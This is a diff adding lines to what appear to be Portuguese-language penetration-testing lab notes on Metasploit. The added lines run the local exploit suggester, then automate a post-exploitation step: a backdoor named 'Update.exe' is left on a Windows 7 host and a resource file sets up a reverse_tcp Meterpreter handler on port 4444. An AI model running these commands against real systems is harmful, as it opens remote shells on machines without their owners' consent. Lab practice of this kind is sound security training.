@@ -182,6 +182,25 @@ show options
 run    # inicia o escaneamento, o processo será demorado
 use post/multi/recon/local_exploit_suggester  #módulo de sugestão
 set session 1
+show options
+set SHOWDESCRIPTION true # comando que descreve os exploits
+run    #esse processo é demorado
+
+#Metodo de pós exploração automatizados
+#deixe o backdoor (Update.exe) rodando no win7, vá no Kali para criar e edita um arquivo
+nano meterpreter.rc #cria o arquivo meterpreter.rc (run command) insira esses comandos no arquivo
+use exploit/multi/handler
+set payload windows/meterpreter/reverse_tcp
+set lhost (ip do kali)
+set lport 4444
+exploit -z    # -z jogar para segundo plano, ctrl o, enter, ctrl
+
+msconsole -r meterpreter.rc  #comando que rodar o meterpreter.rc que criamos de forma automatizada
+sessions # validar a sessão criada
+sessions 1 # se conectar na sessão criada
+sysinfo #validar a sessão
+
+
 
 
 
